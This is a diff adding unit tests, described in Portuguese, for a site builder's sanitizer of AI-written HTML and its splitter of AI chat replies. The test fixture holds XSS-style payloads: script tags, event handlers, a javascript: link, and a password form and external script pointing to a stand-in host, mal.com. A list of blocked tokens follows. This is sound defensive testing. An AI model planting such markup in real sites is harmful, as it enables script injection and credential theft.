@@ -10,6 +10,8 @@ import {
   presetFor,
   renderSite,
   safeHref,
+  sanitizeSiteHtml,
+  splitAiReply,
   normalizeCopy,
   copyOfDoc,
   DNA_OPTIONS,
@@ -376,5 +378,37 @@ describe('site-kit — textos escritos pela IA', () => {
     const again = generateSite(company, { nicheSlug: 'oficinas', layout: 'rota', copy: copyOfDoc(doc) })
     expect(JSON.stringify(again.sections)).toContain('Diagnóstico claro')
     expect(again.seo.description).toBe(doc.seo.description)
+  })
+})
+
+describe('site-kit — site escrito pela IA (chat)', () => {
+  it('remove tudo que executa código ou envia dados, mantém HTML/CSS e o mapa', () => {
+    const dirty = `<html><head><script>steal()</script><style>.a{color:red}</style><meta http-equiv="refresh" content="0;url=https://mal.com"></head>
+<body onload="x()"><a href="javascript:alert(1)">a</a><a href="https://wa.me/5517999999999">wa</a>
+<img src=x onerror=alert(1)><form action="https://mal.com"><input name=senha><button>ok</button></form>
+<iframe src="https://mal.com"></iframe><iframe src="https://www.google.com/maps?q=Rua&output=embed"></iframe>
+<object data="x.swf"></object><SCRIPT src="//mal.com/a.js"></SCRIPT></body></html>`
+    const clean = sanitizeSiteHtml(dirty)
+    expect(clean).toMatch(/^<!doctype html>/i)
+    for (const bad of ['<script', '<SCRIPT', 'onload', 'onerror', 'javascript:', '<form', '<input', 'mal.com', '<object', 'http-equiv']) expect(clean, bad).not.toContain(bad)
+    expect(clean).toContain('.a{color:red}')
+    expect(clean).toContain('https://wa.me/5517999999999')
+    expect(clean).toContain('google.com/maps?q=Rua')
+  })
+
+  it('site com html da IA é exibido no lugar do layout (sempre higienizado)', () => {
+    const doc = generateSite(company, { nicheSlug: 'oficinas' })
+    doc.theme.html = '<html><body><h1>Feito pela IA</h1><script>x()</script></body></html>'
+    const html = renderSite(doc)
+    expect(html).toContain('Feito pela IA')
+    expect(html).not.toContain('<script')
+  })
+
+  it('separa a fala da IA do bloco html; sem html válido devolve null', () => {
+    const r = splitAiReply('Pronto, fiz no estilo pedido.\n```html\n<html><body><section>oi</section></body></html>\n```')
+    expect(r.reply).toBe('Pronto, fiz no estilo pedido.')
+    expect(r.html).toContain('<section>oi</section>')
+    expect(splitAiReply('Não entendi, pode explicar?').html).toBeNull()
+    expect(splitAiReply('```html\n<html><body><div>cortado').html).toContain('cortado')
   })
 })
